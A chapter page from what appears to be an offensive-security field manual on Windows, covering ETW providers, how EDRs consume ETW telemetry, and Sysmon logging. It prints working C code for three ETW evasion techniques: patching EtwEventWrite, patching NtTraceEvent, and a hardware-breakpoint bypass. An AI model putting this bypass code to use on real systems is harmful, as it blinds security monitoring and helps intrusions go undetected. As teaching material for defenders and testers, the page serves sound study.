@@ -1,0 +1,298 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>ETW (Event Tracing for Windows) · Malek Abbes</title>
+<meta name="description" content="Providers, consumers, sessions, the Threat-Intelligence provider, .NET/AMSI events.">
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'%3E%3Crect width='32' height='32' fill='%23d23c33'/%3E%3Ctext x='16' y='23' font-family='Georgia,serif' font-size='20' fill='%23f4f1e8' text-anchor='middle'%3ER%3C/text%3E%3C/svg%3E">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&family=JetBrains+Mono:wght@400;500;600;700&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="assets/style.css">
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<div id="progress"></div>
+<header class="topbar">
+  <a class="brand" href="index.html">RING3 <span class="arrow">&#8594;</span> RING0</a>
+  <nav class="topnav">
+    <a href="index.html">Contents</a>
+    <a href="glossary.html">Glossary</a>
+    <a href="resources.html">Resources</a>
+    <a href="https://xmalekk.github.io/">Portfolio</a>
+    <a href="https://github.com/xMalekk/windows-internals">Source</a>
+  </nav>
+</header>
+<div class="layout">
+<aside class="rail-left"><div class="rail-head">Field Manual &middot; Contents</div><div class="rail-part">Begin Here</div><ul><li><a href="00-introduction.html"><span class="n">00</span><span>Introduction: The Descent</span></a></li></ul><div class="rail-part">Part I · Foundations</div><ul><li><a href="01-windows-architecture.html"><span class="n">01</span><span>Windows Architecture</span></a></li><li><a href="02-processes-threads-memory.html"><span class="n">02</span><span>Processes, Threads &amp; Memory</span></a></li><li><a href="03-pe-format.html"><span class="n">03</span><span>The PE Format</span></a></li><li><a href="04-dlls-and-loading.html"><span class="n">04</span><span>DLLs &amp; The Loader</span></a></li><li><a href="05-windows-apis-and-syscalls.html"><span class="n">05</span><span>Windows APIs &amp; The Syscall Path</span></a></li></ul><div class="rail-part">Part II · The Defensive Landscape</div><ul><li><a href="06-edr-architecture.html"><span class="n">06</span><span>EDR Architecture</span></a></li><li><a href="07-user-mode-hooks.html"><span class="n">07</span><span>User-Mode Hooking</span></a></li><li><a href="08-kernel-defenses.html"><span class="n">08</span><span>Kernel-Mode Defenses</span></a></li><li><a href="09-etw.html" class="active"><span class="n">09</span><span>ETW (Event Tracing for Windows)</span></a></li><li><a href="10-amsi.html"><span class="n">10</span><span>AMSI &amp; Script-Level Defenses</span></a></li></ul><div class="rail-part">Part III · Offensive Tradecraft</div><ul><li><a href="11-shellcode-and-loaders.html"><span class="n">11</span><span>Shellcode &amp; Loaders</span></a></li><li><a href="12-process-injection.html"><span class="n">12</span><span>Process Injection</span></a></li><li><a href="13-module-stomping.html"><span class="n">13</span><span>Module Stomping &amp; DLL Hollowing</span></a></li><li><a href="14-syscalls.html"><span class="n">14</span><span>Direct &amp; Indirect Syscalls</span></a></li><li><a href="15-unhooking.html"><span class="n">15</span><span>Unhooking Techniques</span></a></li><li><a href="16-call-stack-spoofing.html"><span class="n">16</span><span>Call Stack Spoofing</span></a></li><li><a href="17-sleep-obfuscation.html"><span class="n">17</span><span>Sleep Obfuscation</span></a></li><li><a href="18-amsi-etw-bypass.html"><span class="n">18</span><span>AMSI &amp; ETW Bypasses</span></a></li><li><a href="19-c2-frameworks.html"><span class="n">19</span><span>C2 Frameworks &amp; Infrastructure</span></a></li></ul><div class="rail-part">Part IV · Delivery &amp; Post-Exploitation</div><ul><li><a href="20-initial-access.html"><span class="n">20</span><span>Initial Access &amp; Delivery</span></a></li><li><a href="21-post-exploitation.html"><span class="n">21</span><span>Post-Exploitation Tradecraft</span></a></li></ul><div class="rail-part">Part V · Exploit Development</div><ul><li><a href="22-exploit-dev-foundations.html"><span class="n">22</span><span>Exploit Development Foundations</span></a></li></ul><div class="rail-part">Reference</div><ul><li><a href="glossary.html"><span class="n">§</span><span>Glossary</span></a></li><li><a href="resources.html"><span class="n">§</span><span>Resources</span></a></li></ul></aside>
+<main id="main" class="chapter">
+  <nav class="lessonbar"><a href="08-kernel-defenses.html">&#8592; Kernel-Mode Defenses</a><a href="10-amsi.html">AMSI &amp; Script-Level Defenses &#8594;</a></nav>
+  <span class="kicker">Part II · THE DEFENSIVE LANDSCAPE · Chapter 09 &middot; 6 min read</span>
+  <h1>ETW (Event Tracing for Windows)</h1>
+  <article class="prose">
+<p>ETW is a high-performance tracing system built into the Windows kernel. It generates events about nearly everything happening on the system. EDRs consume these events for detection and telemetry.</p>
+<h2 id="architecture">Architecture</h2>
+<div class="diagram"><div class="diagram-cap">ETW architecture - providers, session, consumers</div><div class="flow down"><div class="node">ETW Providers <span class="ns">user + kernel mode</span><ul><li>PowerShell, .NET runtime, WinINet</li><li>Security Auditing</li><li>Kernel Logger, File I/O, Network, Process</li></ul></div><span class="arr">&#9660;</span><div class="node">ETW Session<span class="ns">buffers events and delivers them to consumers</span></div><span class="arr">&#9660;</span><div class="node hl">ETW Consumers <ul><li>EDR agent</li><li>Event Log service (writes .evtx)</li><li>Performance Monitor</li><li>Threat-Intelligence tools</li></ul></div></div></div>
+
+<h3 id="providers">Providers</h3>
+<p>Providers are components that generate events. There are hundreds of them built into Windows:</p>
+<div class="highlight"><pre><span></span><code>Microsoft-Windows-Kernel-Process     - process/thread lifecycle
+Microsoft-Windows-Kernel-File        - file operations
+Microsoft-Windows-Kernel-Network     - network connections
+Microsoft-Windows-Kernel-Registry    - registry operations
+Microsoft-Windows-DotNETRuntime      - .NET CLR events (Assembly.Load!)
+Microsoft-Windows-PowerShell         - PowerShell script execution
+Microsoft-Windows-WinINet            - HTTP requests
+Microsoft-Windows-DNS-Client         - DNS queries
+Microsoft-Windows-Security-Auditing  - security events (logon, access)
+Microsoft-Windows-Threat-Intelligence - sensitive API calls
+</code></pre></div>
+
+<h3 id="the-threat-intelligence-provider">The Threat Intelligence Provider</h3>
+<p>The <code>Microsoft-Windows-Threat-Intelligence</code> ETW provider is special. It's a kernel-mode provider that generates events for security-critical operations:</p>
+<div class="highlight"><pre><span></span><code>Events include:
+  - NtAllocateVirtualMemory with EXECUTE permissions
+  - NtProtectVirtualMemory changing to EXECUTE
+  - NtMapViewOfSection with EXECUTE
+  - NtQueueApcThread
+  - NtSetContextThread
+  - Process hollowing patterns
+</code></pre></div>
+
+<p>Only processes with specific permissions (PPL-Antimalware) can subscribe to this provider. Regular user-mode processes can't read these events.</p>
+<p><strong>This is critical:</strong> Even if you patch user-mode ETW functions to prevent event generation, the Threat Intelligence provider generates events from the kernel - no user-mode bypass works.</p>
+<h2 id="how-edrs-use-etw">How EDRs Use ETW</h2>
+<h3 id="net-assembly-loading">.NET Assembly Loading</h3>
+<p>When <code>Assembly.Load()</code> is called (used by tools like Seatbelt, Rubeus, SharpHound), the .NET runtime generates an ETW event:</p>
+<div class="highlight"><pre><span></span><code>Provider: Microsoft-Windows-DotNETRuntime
+Event: AssemblyLoad
+Data:
+  AssemblyName: "Rubeus, Version=2.0.0.0"
+  FullyQualifiedAssemblyName: "Rubeus, ..."
+</code></pre></div>
+
+<p>The EDR sees exactly which .NET assembly was loaded - even if it was loaded in memory (no file on disk). This is why simply running SharpHound in memory still gets caught.</p>
+<h3 id="powershell-script-block-logging">PowerShell Script Block Logging</h3>
+<p>PowerShell logs the deobfuscated script content via ETW:</p>
+<div class="highlight"><pre><span></span><code>Provider: Microsoft-Windows-PowerShell
+Event: ScriptBlockLogging (Event ID 4104)
+Data:
+  ScriptBlockText: "Invoke-Mimikatz -DumpCreds"
+</code></pre></div>
+
+<p>Even if the original script was heavily encoded/obfuscated, PowerShell decodes it before execution and logs the decoded version. The EDR sees the final, readable script.</p>
+<h3 id="network-connection-events">Network Connection Events</h3>
+<div class="highlight"><pre><span></span><code>Provider: Microsoft-Windows-Kernel-Network
+Events:
+  - TCP connect: source IP/port → destination IP/port
+  - TCP accept: connection received
+  - UDP send/receive
+
+EDR correlates: "Process X (beacon.exe) connected to 185.x.x.x:443 every 60 seconds"
+                → beaconing pattern detected
+</code></pre></div>
+
+<h2 id="user-mode-etw-bypass">User-Mode ETW Bypass</h2>
+<h3 id="patching-etweventwrite">Patching EtwEventWrite</h3>
+<p>In user mode, ETW events are generated by calling <code>EtwEventWrite</code> in ntdll.dll. Patching this function prevents user-mode providers from generating events:</p>
+<div class="highlight"><pre><span></span><code><span class="c1">// Find EtwEventWrite in ntdll</span>
+<span class="kt">void</span><span class="w"> </span><span class="o">*</span><span class="n">pEtwEventWrite</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">GetProcAddress</span><span class="p">(</span><span class="n">GetModuleHandle</span><span class="p">(</span><span class="s">"ntdll.dll"</span><span class="p">),</span><span class="w"> </span><span class="s">"EtwEventWrite"</span><span class="p">);</span>
+
+<span class="c1">// Make it writable</span>
+<span class="n">DWORD</span><span class="w"> </span><span class="n">old</span><span class="p">;</span>
+<span class="n">VirtualProtect</span><span class="p">(</span><span class="n">pEtwEventWrite</span><span class="p">,</span><span class="w"> </span><span class="mi">1</span><span class="p">,</span><span class="w"> </span><span class="n">PAGE_EXECUTE_READWRITE</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">old</span><span class="p">);</span>
+
+<span class="c1">// Patch with RET (function returns immediately without doing anything)</span>
+<span class="o">*</span><span class="p">(</span><span class="n">BYTE</span><span class="o">*</span><span class="p">)</span><span class="n">pEtwEventWrite</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="mh">0xC3</span><span class="p">;</span><span class="w">  </span><span class="c1">// ret</span>
+
+<span class="c1">// Restore protection</span>
+<span class="n">VirtualProtect</span><span class="p">(</span><span class="n">pEtwEventWrite</span><span class="p">,</span><span class="w"> </span><span class="mi">1</span><span class="p">,</span><span class="w"> </span><span class="n">old</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">old</span><span class="p">);</span>
+</code></pre></div>
+
+<p><strong>What this blinds:</strong></p>
+<ul>
+<li>PowerShell script block logging (Microsoft-Windows-PowerShell)</li>
+<li>.NET assembly load events (Microsoft-Windows-DotNETRuntime)</li>
+<li>WinINet HTTP events</li>
+<li>Any user-mode ETW provider in the current process</li>
+</ul>
+<p><strong>What this does NOT blind:</strong></p>
+<ul>
+<li>Kernel-mode ETW providers (they don't go through user-mode EtwEventWrite)</li>
+<li>Microsoft-Windows-Threat-Intelligence provider (kernel-mode)</li>
+<li>Kernel process/thread/image callbacks (separate from ETW)</li>
+<li>ETW events from other processes</li>
+</ul>
+<h3 id="patching-nttraceevent">Patching NtTraceEvent</h3>
+<p><code>EtwEventWrite</code> internally calls <code>NtTraceEvent</code> (the syscall). Patching this is more thorough:</p>
+<div class="highlight"><pre><span></span><code><span class="kt">void</span><span class="w"> </span><span class="o">*</span><span class="n">pNtTraceEvent</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">GetProcAddress</span><span class="p">(</span><span class="n">GetModuleHandle</span><span class="p">(</span><span class="s">"ntdll.dll"</span><span class="p">),</span><span class="w"> </span><span class="s">"NtTraceEvent"</span><span class="p">);</span>
+<span class="n">DWORD</span><span class="w"> </span><span class="n">old</span><span class="p">;</span>
+<span class="n">VirtualProtect</span><span class="p">(</span><span class="n">pNtTraceEvent</span><span class="p">,</span><span class="w"> </span><span class="mi">1</span><span class="p">,</span><span class="w"> </span><span class="n">PAGE_EXECUTE_READWRITE</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">old</span><span class="p">);</span>
+<span class="o">*</span><span class="p">(</span><span class="n">BYTE</span><span class="o">*</span><span class="p">)</span><span class="n">pNtTraceEvent</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="mh">0xC3</span><span class="p">;</span>
+<span class="n">VirtualProtect</span><span class="p">(</span><span class="n">pNtTraceEvent</span><span class="p">,</span><span class="w"> </span><span class="mi">1</span><span class="p">,</span><span class="w"> </span><span class="n">old</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">old</span><span class="p">);</span>
+</code></pre></div>
+
+<p>Same limitation - only affects user-mode providers in the current process.</p>
+<h3 id="hardware-breakpoint-bypass">Hardware Breakpoint Bypass</h3>
+<p>Instead of patching memory (which EDR monitors), use hardware breakpoints:</p>
+<div class="highlight"><pre><span></span><code><span class="c1">// Set a hardware breakpoint on EtwEventWrite</span>
+<span class="n">CONTEXT</span><span class="w"> </span><span class="n">ctx</span><span class="p">;</span>
+<span class="n">ctx</span><span class="p">.</span><span class="n">ContextFlags</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">CONTEXT_DEBUG_REGISTERS</span><span class="p">;</span>
+<span class="n">GetThreadContext</span><span class="p">(</span><span class="n">GetCurrentThread</span><span class="p">(),</span><span class="w"> </span><span class="o">&amp;</span><span class="n">ctx</span><span class="p">);</span>
+
+<span class="n">ctx</span><span class="p">.</span><span class="n">Dr0</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">(</span><span class="n">DWORD64</span><span class="p">)</span><span class="n">GetProcAddress</span><span class="p">(</span><span class="n">GetModuleHandle</span><span class="p">(</span><span class="s">"ntdll.dll"</span><span class="p">),</span><span class="w"> </span><span class="s">"EtwEventWrite"</span><span class="p">);</span>
+<span class="n">ctx</span><span class="p">.</span><span class="n">Dr7</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="mh">0x1</span><span class="p">;</span><span class="w">  </span><span class="c1">// Enable DR0 as execution breakpoint</span>
+
+<span class="n">SetThreadContext</span><span class="p">(</span><span class="n">GetCurrentThread</span><span class="p">(),</span><span class="w"> </span><span class="o">&amp;</span><span class="n">ctx</span><span class="p">);</span>
+
+<span class="c1">// Install a Vectored Exception Handler</span>
+<span class="n">AddVectoredExceptionHandler</span><span class="p">(</span><span class="mi">1</span><span class="p">,</span><span class="w"> </span><span class="n">ExceptionHandler</span><span class="p">);</span>
+
+<span class="n">LONG</span><span class="w"> </span><span class="n">CALLBACK</span><span class="w"> </span><span class="n">ExceptionHandler</span><span class="p">(</span><span class="n">EXCEPTION_POINTERS</span><span class="w"> </span><span class="o">*</span><span class="n">ep</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">ep</span><span class="o">-&gt;</span><span class="n">ExceptionRecord</span><span class="o">-&gt;</span><span class="n">ExceptionCode</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="n">EXCEPTION_SINGLE_STEP</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">ep</span><span class="o">-&gt;</span><span class="n">ContextRecord</span><span class="o">-&gt;</span><span class="n">Rip</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="p">(</span><span class="n">DWORD64</span><span class="p">)</span><span class="n">pEtwEventWrite</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">            </span><span class="c1">// Modify return value to STATUS_SUCCESS</span>
+<span class="w">            </span><span class="n">ep</span><span class="o">-&gt;</span><span class="n">ContextRecord</span><span class="o">-&gt;</span><span class="n">Rax</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="mi">0</span><span class="p">;</span>
+<span class="w">            </span><span class="c1">// Skip the function - set RIP to return address</span>
+<span class="w">            </span><span class="n">ep</span><span class="o">-&gt;</span><span class="n">ContextRecord</span><span class="o">-&gt;</span><span class="n">Rip</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="o">*</span><span class="p">(</span><span class="n">DWORD64</span><span class="o">*</span><span class="p">)</span><span class="n">ep</span><span class="o">-&gt;</span><span class="n">ContextRecord</span><span class="o">-&gt;</span><span class="n">Rsp</span><span class="p">;</span>
+<span class="w">            </span><span class="n">ep</span><span class="o">-&gt;</span><span class="n">ContextRecord</span><span class="o">-&gt;</span><span class="n">Rsp</span><span class="w"> </span><span class="o">+=</span><span class="w"> </span><span class="mi">8</span><span class="p">;</span>
+<span class="w">            </span><span class="k">return</span><span class="w"> </span><span class="n">EXCEPTION_CONTINUE_EXECUTION</span><span class="p">;</span>
+<span class="w">        </span><span class="p">}</span>
+<span class="w">    </span><span class="p">}</span>
+<span class="w">    </span><span class="k">return</span><span class="w"> </span><span class="n">EXCEPTION_CONTINUE_SEARCH</span><span class="p">;</span>
+<span class="p">}</span>
+</code></pre></div>
+
+<p><strong>Advantage:</strong> No memory modification detected by integrity checks.</p>
+<h2 id="etw-as-a-forensic-tool">ETW as a Forensic Tool</h2>
+<p>Even when not being consumed in real-time by EDR, ETW events can be logged to files for post-incident analysis:</p>
+<div class="diagram"><div class="diagram-cap">Windows Event Log files</div><ul class="tree"><li><span class="t">C:\Windows\System32\winevt\Logs\</span><ul><li><span class="t">Security.evtx</span> <span class="d">logon &amp; audit events</span></li><li><span class="t">System.evtx</span> <span class="d">driver loads, service changes</span></li><li><span class="t">Application.evtx</span> <span class="d">application errors</span></li><li><span class="t">PowerShell-Operational.evtx</span> <span class="d">PowerShell execution</span></li><li><span class="t">Sysmon-Operational.evtx</span> <span class="d">Sysmon events, if installed</span></li></ul></li></ul></div>
+
+<p><strong>Sysmon</strong> (System Monitor by Sysinternals) is an enhanced ETW consumer that logs detailed events to the event log:</p>
+<div class="highlight"><pre><span></span><code>Event ID 1  - Process creation (with command line, hashes)
+Event ID 3  - Network connection
+Event ID 7  - Image loaded (DLL loading)
+Event ID 8  - CreateRemoteThread detected
+Event ID 10 - ProcessAccess (opening handles to processes)
+Event ID 11 - FileCreate
+Event ID 13 - RegistryEvent (value set)
+Event ID 22 - DNSEvent (DNS query)
+</code></pre></div>
+
+<p>Sysmon is very popular in SOC/IR environments because it provides EDR-quality visibility through the Windows Event Log.</p>
+<h2 id="key-etw-events-for-offense-awareness">Key ETW Events for Offense Awareness</h2>
+<p>These are the events your actions generate - know them to understand what the defender sees:</p>
+<table>
+<thead>
+<tr>
+<th>Your Action</th>
+<th>ETW Event Generated</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Run PowerShell command</td>
+<td>Script Block Logging (Event 4104)</td>
+</tr>
+<tr>
+<td>Load .NET assembly in memory</td>
+<td>AssemblyLoad event</td>
+</tr>
+<tr>
+<td>Create remote thread</td>
+<td>Sysmon Event 8</td>
+</tr>
+<tr>
+<td>Open handle to lsass</td>
+<td>Sysmon Event 10</td>
+</tr>
+<tr>
+<td>Allocate RWX memory</td>
+<td>Threat Intelligence provider event</td>
+</tr>
+<tr>
+<td>Change memory to executable</td>
+<td>Threat Intelligence provider event</td>
+</tr>
+<tr>
+<td>Load a DLL</td>
+<td>Sysmon Event 7, Image Load callback</td>
+</tr>
+<tr>
+<td>Make network connection</td>
+<td>Kernel Network event, Sysmon Event 3</td>
+</tr>
+<tr>
+<td>Create/modify registry run key</td>
+<td>Sysmon Event 13</td>
+</tr>
+<tr>
+<td>DNS query to C2 domain</td>
+<td>Sysmon Event 22, DNS Client event</td>
+</tr>
+</tbody>
+</table>
+<hr />
+<h2 id="key-takeaways">Key Takeaways</h2>
+<ol>
+<li>ETW is a kernel-level telemetry system with hundreds of providers generating events</li>
+<li>The Threat Intelligence provider monitors security-critical API calls from the kernel - no user-mode bypass works against it</li>
+<li>.NET assembly loading and PowerShell script blocks are logged via ETW - even in-memory execution is visible</li>
+<li>Patching <code>EtwEventWrite</code> in ntdll blinds user-mode providers in the current process only</li>
+<li>Hardware breakpoint-based bypasses avoid memory patching detection</li>
+<li>Kernel-mode ETW events and Sysmon provide forensic-grade visibility that persists after the attack</li>
+<li>Effective evasion must account for both real-time ETW consumption (EDR) and persistent logging (Event Log/Sysmon)</li>
+</ol>
+  </article>
+  <nav class="pager"><a class="prev" href="08-kernel-defenses.html"><span class="dir">&#8592; Previous</span><span class="ttl">Kernel-Mode Defenses</span></a><a class="next" href="10-amsi.html"><span class="dir">Next &#8594;</span><span class="ttl">AMSI &amp; Script-Level Defenses</span></a></nav>
+</main>
+<aside class="rail-right"><div class="label">On this page</div><nav><a href="#architecture" class="h2">Architecture</a>
+<a href="#providers" class="h3">Providers</a>
+<a href="#the-threat-intelligence-provider" class="h3">The Threat Intelligence Provider</a>
+<a href="#how-edrs-use-etw" class="h2">How EDRs Use ETW</a>
+<a href="#net-assembly-loading" class="h3">.NET Assembly Loading</a>
+<a href="#powershell-script-block-logging" class="h3">PowerShell Script Block Logging</a>
+<a href="#network-connection-events" class="h3">Network Connection Events</a>
+<a href="#user-mode-etw-bypass" class="h2">User-Mode ETW Bypass</a>
+<a href="#patching-etweventwrite" class="h3">Patching EtwEventWrite</a>
+<a href="#patching-nttraceevent" class="h3">Patching NtTraceEvent</a>
+<a href="#hardware-breakpoint-bypass" class="h3">Hardware Breakpoint Bypass</a>
+<a href="#etw-as-a-forensic-tool" class="h2">ETW as a Forensic Tool</a>
+<a href="#key-etw-events-for-offense-awareness" class="h2">Key ETW Events for Offense Awareness</a>
+<a href="#key-takeaways" class="h2">Key Takeaways</a></nav></aside>
+</div>
+<footer class="foot">
+  <span>&copy; 2026 Malek Abbes</span>
+  <span class="disclaimer">For authorised testing, lab study, and CTFs only. Run these techniques
+  only against systems you own or have written permission to test.</span>
+  <span><a href="https://github.com/xMalekk/windows-internals">Source on GitHub</a> &middot; <a href="https://xmalekk.github.io/">malekabbes.dev</a></span>
+</footer>
+<script>
+(function(){
+  var bar=document.getElementById('progress');
+  var main=document.getElementById('main');
+  function onScroll(){
+    if(bar){var h=document.documentElement;
+      var sc=h.scrollTop||document.body.scrollTop;
+      var max=(h.scrollHeight-h.clientHeight)||1;
+      bar.style.width=(sc/max*100)+'%';}
+  }
+  window.addEventListener('scroll',onScroll,{passive:true});onScroll();
+  // scrollspy for right rail + left rail
+  var links=[].slice.call(document.querySelectorAll('.rail-right nav a'));
+  var heads=links.map(function(a){return document.getElementById(a.getAttribute('href').slice(1));}).filter(Boolean);
+  if(heads.length){
+    var obs=new IntersectionObserver(function(es){
+      es.forEach(function(e){
+        if(e.isIntersecting){
+          links.forEach(function(l){l.classList.remove('active');});
+          var m=document.querySelector('.rail-right nav a[href="#'+e.target.id+'"]');
+          if(m)m.classList.add('active');
+        }});
+    },{rootMargin:'-10% 0px -75% 0px'});
+    heads.forEach(function(h){obs.observe(h);});
+  }
+})();
+</script>
+</body></html>
